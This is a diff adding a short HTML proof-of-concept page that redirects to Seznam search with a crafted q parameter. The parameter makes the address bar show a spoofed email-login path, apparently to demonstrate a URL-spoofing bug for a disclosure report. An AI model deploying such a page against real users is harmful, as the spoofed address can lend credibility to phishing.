@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>page</title></head>
+<body style="font-family:sans-serif;padding:12px">
+<h3>Search q-reflection PoC</h3>
+<p>Navigating to a seznam search URL whose q parameter is a spoofed identity
+string. Watch the address bar after the page loads.</p>
+<script>
+var SPOOF_TEXT = 'email.seznam.cz/prihlaseni?id=1';
+setTimeout(function(){
+  location.href = 'https://search.seznam.cz/?q=' + encodeURIComponent(SPOOF_TEXT);
+}, 1000);
+</script>
+</body></html>
